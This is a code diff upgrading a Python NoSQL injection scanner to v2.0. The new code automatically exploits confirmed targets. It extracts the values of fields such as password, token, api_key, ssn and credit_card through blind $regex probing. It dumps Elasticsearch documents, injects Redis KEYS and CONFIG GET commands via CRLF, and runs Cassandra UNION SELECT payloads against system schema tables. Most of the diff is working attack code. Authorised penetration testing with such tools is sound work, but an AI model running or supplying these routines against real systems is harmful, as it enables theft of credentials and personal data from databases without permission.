@@ -1,7 +1,12 @@
 """
-NoSQL Injection Scanner v1.0 — MongoDB, CouchDB, Redis Injection Detection
+NoSQL Injection Scanner v2.0 — MongoDB, CouchDB, Redis Injection Detection
 
-Features:
+v2.0 upgrades:
+  ▸ Schema enumeration via blind $regex (field-name brute + value extraction)
+  ▸ Multi-DB dump: Elasticsearch _search, Redis KEYS/CONFIG GET, Cassandra system_schema
+  ▸ Severity classification: critical/high/medium/low on every finding
+
+v1.0 features:
 1. MongoDB operator injection ($gt, $ne, $regex, $where, $exists)
 2. JSON body injection (replace string values with operator objects)
 3. Authentication bypass testing
@@ -11,7 +16,7 @@ Features:
 7. Array injection for parameter pollution
 8. Error-based detection (leaked error messages)
 
-Supports: MongoDB, CouchDB, Redis (via SSRF), Cassandra
+Supports: MongoDB, CouchDB, Redis (via SSRF), Cassandra, Elasticsearch
 Integrates with: WAFDetector, SQLiScanner (shared param extraction)
 """
 
@@ -295,6 +300,33 @@ class NoSQLScanner:
         # Step 8: Cassandra CQL injection
         cql_results = await self._test_cassandra_cql(url, params, session, html_body, headers)
         results.extend(cql_results)
+
+        # ── v2.0: Classify severity on every finding ──
+        for r in results:
+            self.classify_severity(r)
+
+        # ── v2.0: Schema enumeration (blind $regex) on first confirmed blind param ──
+        for r in results:
+            if r.vulnerable and r.nosql_type in ("operator", "boolean_blind") and r.injection_point == "url":
+                try:
+                    schema = await self.enumerate_schema_blind(url, r.parameter, session, max_fields=15)
+                    if schema:
+                        r.data_leaked = json.dumps(schema, indent=2)[:2000]
+                        r.severity = "critical"
+                        logger.info(f"[NoSQL] Schema enum found {len(schema)} fields on {url[:60]}")
+                except Exception as e:
+                    logger.debug(f"[NoSQL] Schema enum error: {e}")
+                break  # Only enumerate once per URL
+
+        # ── v2.0: Multi-DB dump on confirmed targets ──
+        if results:
+            confirmed_db = next((r.dbms for r in results if r.vulnerable), "")
+            if confirmed_db in ("elasticsearch", "redis", "cassandra"):
+                try:
+                    dump_results = await self.multi_db_dump(url, session, confirmed_db)
+                    results.extend(dump_results)
+                except Exception as e:
+                    logger.debug(f"[NoSQL] Multi-DB dump error: {e}")
 
         if results:
             logger.info(f"[NoSQL] Found {len(results)} NoSQL injection issues on {url[:60]}")
@@ -1339,3 +1371,401 @@ class NoSQLScanner:
                     continue
 
         return results
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0: SCHEMA ENUMERATION VIA BLIND $regex
+    # ══════════════════════════════════════════════════════════════
+    #  After confirming a blind NoSQL injection, we brute-force
+    #  field names character-by-character using $regex on each
+    #  candidate field, then extract values with extract_field_blind.
+
+    COMMON_FIELD_NAMES = [
+        "username", "password", "email", "name", "role", "token",
+        "secret", "api_key", "apikey", "admin", "flag", "hash",
+        "salt", "session", "credit_card", "ssn", "phone", "address",
+        "first_name", "last_name", "user", "pass", "passwd", "pwd",
+        "key", "access_token", "refresh_token", "auth", "otp",
+    ]
+
+    async def enumerate_schema_blind(
+        self, url: str, param: str, session: aiohttp.ClientSession,
+        max_fields: int = 20,
+    ) -> Dict[str, List[str]]:
+        """Enumerate MongoDB field names via blind $regex probing.
+
+        For each candidate field name, injects ``field[$regex]=.*`` and
+        checks whether the response looks like a true-condition. Discovered
+        fields are then extracted with ``extract_field_blind``.
+
+        Returns:
+            ``{"field_name": ["extracted_value", ...], ...}``
+        """
+        discovered: Dict[str, List[str]] = {}
+        parsed = urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+
+        if param not in params:
+            return discovered
+
+        # True-condition baseline: param[$regex]=.*
+        try:
+            true_params = {k: (v[0] if isinstance(v, list) else v) for k, v in params.items()}
+            true_params[f"{param}[$ne]"] = ""
+            if param in true_params:
+                del true_params[param]
+            true_url = urlunparse((parsed.scheme, parsed.netloc, parsed.path,
+                                  parsed.params, urlencode(true_params), parsed.fragment))
+            async with session.get(true_url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                true_body = await resp.text(errors='replace')
+                true_len = len(true_body)
+        except Exception:
+            return discovered
+
+        # False-condition baseline
+        try:
+            false_params = {k: (v[0] if isinstance(v, list) else v) for k, v in params.items()}
+            false_params[f"{param}[$regex]"] = "^impossible_val_xyz_99999$"
+            if param in false_params:
+                del false_params[param]
+            false_url = urlunparse((parsed.scheme, parsed.netloc, parsed.path,
+                                   parsed.params, urlencode(false_params), parsed.fragment))
+            async with session.get(false_url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                false_body = await resp.text(errors='replace')
+                false_len = len(false_body)
+        except Exception:
+            return discovered
+
+        if abs(true_len - false_len) < 50:
+            return discovered  # Blind not viable
+
+        logger.info(f"[NoSQL] Schema enum started on {url} via param '{param}'")
+
+        for field_name in self.COMMON_FIELD_NAMES[:max_fields]:
+            try:
+                test_params = {k: (v[0] if isinstance(v, list) else v) for k, v in params.items()}
+                # Inject $regex on the candidate field
+                test_params[f"{field_name}[$regex]"] = ".*"
+                # Keep the confirmed-vulnerable param satisfied
+                test_params[f"{param}[$ne]"] = ""
+                for rm in (param, field_name):
+                    if rm in test_params and rm not in (f"{param}[$ne]", f"{field_name}[$regex]"):
+                        del test_params[rm]
+
+                test_url = urlunparse((parsed.scheme, parsed.netloc, parsed.path,
+                                      parsed.params, urlencode(test_params), parsed.fragment))
+
+                async with session.get(test_url, ssl=False,
+                                      timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                    body = await resp.text(errors='replace')
+
+                dist_true = abs(len(body) - true_len)
+                dist_false = abs(len(body) - false_len)
+                if dist_true < dist_false:
+                    # Field exists! Extract its value.
+                    value = await self.extract_field_blind(
+                        url, param, session,
+                        charset="abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789@._-",
+                        max_length=48,
+                        field_name=field_name,
+                    )
+                    discovered[field_name] = [value] if value else ["(exists, extraction failed)"]
+                    logger.info(f"[NoSQL] Schema enum: field '{field_name}' = '{value[:30]}...'")
+            except Exception as e:
+                logger.debug(f"[NoSQL] Schema enum error for '{field_name}': {e}")
+
+            await asyncio.sleep(0.05)
+
+        return discovered
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0: MULTI-DB DUMP (ES _search, Redis KEYS/CONFIG, Cassandra)
+    # ══════════════════════════════════════════════════════════════
+
+    async def multi_db_dump(
+        self, url: str, session: aiohttp.ClientSession,
+        confirmed_db: str = "",
+    ) -> List[NoSQLResult]:
+        """Auto-dump data from confirmed NoSQL targets.
+
+        Dispatches to DB-specific dump routines based on ``confirmed_db``.
+        Falls back to trying all three if no specific DB is confirmed.
+
+        Returns additional NoSQLResult entries with ``data_leaked`` populated.
+        """
+        results: List[NoSQLResult] = []
+
+        db = confirmed_db.lower() if confirmed_db else ""
+
+        if db in ("", "elasticsearch"):
+            results.extend(await self._dump_elasticsearch(url, session))
+        if db in ("", "redis"):
+            results.extend(await self._dump_redis(url, session))
+        if db in ("", "cassandra"):
+            results.extend(await self._dump_cassandra_schema(url, session))
+
+        return results
+
+    # ── Elasticsearch _search dump ──────────────────────────────
+
+    async def _dump_elasticsearch(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> List[NoSQLResult]:
+        """Attempt to dump data via Elasticsearch _search API.
+
+        Tries common ES endpoints: /_search, /_all/_search, /INDEX/_search.
+        If hits are returned, data is captured into ``data_leaked``.
+        """
+        results: List[NoSQLResult] = []
+        parsed = urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
+
+        es_dump_endpoints = [
+            f"{base}/_search?size=50&pretty",
+            f"{base}/_all/_search?size=50&pretty",
+            f"{base}/_cat/indices?v",
+            f"{base}/_mapping?pretty",
+        ]
+
+        # Try to discover index names from /_cat/indices first
+        discovered_indices: List[str] = []
+        try:
+            async with session.get(f"{base}/_cat/indices?format=json", ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                if resp.status == 200:
+                    body = await resp.text(errors='replace')
+                    try:
+                        indices = json.loads(body)
+                        discovered_indices = [
+                            idx.get("index", "") for idx in indices
+                            if not idx.get("index", "").startswith(".")
+                        ][:10]
+                    except Exception:
+                        pass
+        except Exception:
+            pass
+
+        for idx in discovered_indices:
+            es_dump_endpoints.append(f"{base}/{idx}/_search?size=50&pretty")
+
+        for endpoint in es_dump_endpoints:
+            try:
+                async with self._semaphore:
+                    async with session.get(endpoint, ssl=False,
+                                          timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                        body = await resp.text(errors='replace')
+                        status = resp.status
+
+                if status != 200:
+                    continue
+
+                # Check for actual ES data
+                is_data = bool(re.search(r'"_source"\s*:', body) or
+                              re.search(r'"hits"\s*:\s*\{', body))
+                is_index_list = '"index"' in body and '"docs.count"' in body
+
+                if is_data or is_index_list:
+                    leak_type = "index_listing" if is_index_list else "document_dump"
+                    results.append(NoSQLResult(
+                        url=endpoint,
+                        parameter="(_search)",
+                        vulnerable=True,
+                        nosql_type=f"data_dump_{leak_type}",
+                        dbms="elasticsearch",
+                        payload_used=endpoint,
+                        evidence=f"ES {leak_type}: {len(body)} bytes",
+                        data_leaked=body[:2000],
+                        confidence=0.90,
+                        injection_point="url",
+                        severity="critical",
+                    ))
+                    logger.warning(f"[NoSQL][ES] Data dump via {endpoint}")
+            except Exception as e:
+                logger.debug(f"[NoSQL][ES] Dump error for {endpoint}: {e}")
+
+        # POST _search with match_all
+        try:
+            async with self._semaphore:
+                async with session.post(
+                    f"{base}/_search", json={"query": {"match_all": {}}, "size": 50},
+                    ssl=False, headers={"Content-Type": "application/json"},
+                    timeout=aiohttp.ClientTimeout(total=self.timeout),
+                ) as resp:
+                    body = await resp.text(errors='replace')
+                    if resp.status == 200 and '"_source"' in body:
+                        results.append(NoSQLResult(
+                            url=f"{base}/_search",
+                            parameter="(match_all)",
+                            vulnerable=True,
+                            nosql_type="data_dump_match_all",
+                            dbms="elasticsearch",
+                            payload_used='{"query":{"match_all":{}},"size":50}',
+                            evidence=f"ES match_all returned data: {len(body)} bytes",
+                            data_leaked=body[:2000],
+                            confidence=0.95,
+                            injection_point="json_body",
+                            severity="critical",
+                        ))
+        except Exception as e:
+            logger.debug(f"[NoSQL][ES] match_all dump error: {e}")
+
+        return results
+
+    # ── Redis KEYS / CONFIG GET dump ────────────────────────────
+
+    async def _dump_redis(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> List[NoSQLResult]:
+        """Attempt to dump Redis keys/config via CRLF command injection.
+
+        Injects KEYS *, CONFIG GET *, and INFO commands through the already-
+        confirmed injection point. Data is captured into ``data_leaked``.
+        """
+        results: List[NoSQLResult] = []
+        parsed = urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+
+        redis_dump_commands = [
+            ("KEYS_star", "%0d%0aKEYS *%0d%0a", r'(\*\d+\r?\n|^\$\d+\r?\n)'),
+            ("CONFIG_GET", "%0d%0aCONFIG GET *%0d%0a", r'(requirepass|dir|dbfilename|bind)'),
+            ("INFO_server", "%0d%0aINFO server%0d%0a", r'(redis_version:|uptime_in_seconds:)'),
+            ("INFO_keyspace", "%0d%0aINFO keyspace%0d%0a", r'(db\d+:keys=)'),
+            ("DBSIZE", "%0d%0aDBSIZE%0d%0a", r':\d+'),
+        ]
+
+        for pname in list(params.keys())[:self.max_params]:
+            for cmd_name, payload, pattern in redis_dump_commands:
+                try:
+                    test_params = {k: (v[0] if isinstance(v, list) else v)
+                                   for k, v in params.items()}
+                    test_params[pname] = payload
+                    test_url = urlunparse((
+                        parsed.scheme, parsed.netloc, parsed.path,
+                        parsed.params, urlencode(test_params, safe='%'),
+                        parsed.fragment,
+                    ))
+
+                    async with self._semaphore:
+                        async with session.get(test_url, ssl=False,
+                                              timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                            body = await resp.text(errors='replace')
+
+                    if re.search(pattern, body):
+                        results.append(NoSQLResult(
+                            url=url,
+                            parameter=pname,
+                            vulnerable=True,
+                            nosql_type=f"data_dump_{cmd_name}",
+                            dbms="redis",
+                            payload_used=f"{pname}={cmd_name}",
+                            evidence=f"Redis {cmd_name} returned data",
+                            data_leaked=body[:2000],
+                            confidence=0.85,
+                            injection_point="url",
+                            severity="critical",
+                        ))
+                        logger.warning(f"[NoSQL][Redis] Data dump via {cmd_name} on '{pname}'")
+
+                except Exception as e:
+                    logger.debug(f"[NoSQL][Redis] Dump error: {e}")
+
+        return results
+
+    # ── Cassandra system_schema dump ────────────────────────────
+
+    async def _dump_cassandra_schema(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> List[NoSQLResult]:
+        """Attempt to dump Cassandra schema via CQL injection.
+
+        Injects ``UNION SELECT ... FROM system_schema.tables`` and
+        ``system_schema.columns`` to enumerate keyspaces, tables, columns.
+        """
+        results: List[NoSQLResult] = []
+        parsed = urlparse(url)
+        params = parse_qs(parsed.query, keep_blank_values=True)
+
+        cql_dump_payloads = [
+            ("system_schema_tables",
+             "' UNION ALL SELECT keyspace_name,table_name FROM system_schema.tables--",
+             r'(system|system_auth|system_schema)'),
+            ("system_schema_columns",
+             "' UNION ALL SELECT keyspace_name,column_name FROM system_schema.columns--",
+             r'(keyspace_name|column_name|partition_key)'),
+            ("system_schema_keyspaces",
+             "' UNION ALL SELECT keyspace_name,durable_writes FROM system_schema.keyspaces--",
+             r'(true|false|SimpleStrategy)'),
+        ]
+
+        for pname in list(params.keys())[:self.max_params]:
+            for dump_name, payload, pattern in cql_dump_payloads:
+                try:
+                    test_params = {k: (v[0] if isinstance(v, list) else v)
+                                   for k, v in params.items()}
+                    test_params[pname] = payload
+                    test_url = urlunparse((
+                        parsed.scheme, parsed.netloc, parsed.path,
+                        parsed.params, urlencode(test_params),
+                        parsed.fragment,
+                    ))
+
+                    async with self._semaphore:
+                        async with session.get(test_url, ssl=False,
+                                              timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                            body = await resp.text(errors='replace')
+
+                    if re.search(pattern, body, re.I):
+                        results.append(NoSQLResult(
+                            url=url,
+                            parameter=pname,
+                            vulnerable=True,
+                            nosql_type=f"schema_dump_{dump_name}",
+                            dbms="cassandra",
+                            payload_used=f"{pname}={dump_name}",
+                            evidence=f"Cassandra {dump_name} returned schema data",
+                            data_leaked=body[:2000],
+                            confidence=0.80,
+                            injection_point="url",
+                            severity="critical",
+                        ))
+                        logger.warning(f"[NoSQL][CQL] Schema dump via {dump_name}")
+                except Exception as e:
+                    logger.debug(f"[NoSQL][CQL] Dump error: {e}")
+
+        return results
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0: SEVERITY CLASSIFICATION
+    # ══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def classify_severity(result: 'NoSQLResult') -> str:
+        """Classify severity for a NoSQLResult based on type, DB, data leaked.
+
+        Returns one of: critical, high, medium, low.
+        Mutates ``result.severity`` in-place and returns it.
+        """
+        sev = "medium"
+
+        # Critical: RCE, auth bypass, data dump, JS injection, schema dump
+        if result.nosql_type in (
+            "auth_bypass", "js_injection", "time_blind", "command_injection",
+        ):
+            sev = "critical"
+        elif result.nosql_type.startswith("data_dump") or result.nosql_type.startswith("schema_dump"):
+            sev = "critical"
+        elif result.nosql_type == "query_injection" and result.data_leaked:
+            sev = "critical"
+        # High: confirmed operator injection, boolean blind
+        elif result.nosql_type in ("operator", "boolean_blind", "cql_injection"):
+            sev = "high"
+        # Medium: error-based only
+        elif result.nosql_type == "error":
+            sev = "medium"
+        # Data leaked always bumps to critical
+        if result.data_leaked:
+            sev = "critical"
+
+        result.severity = sev
+        return sev
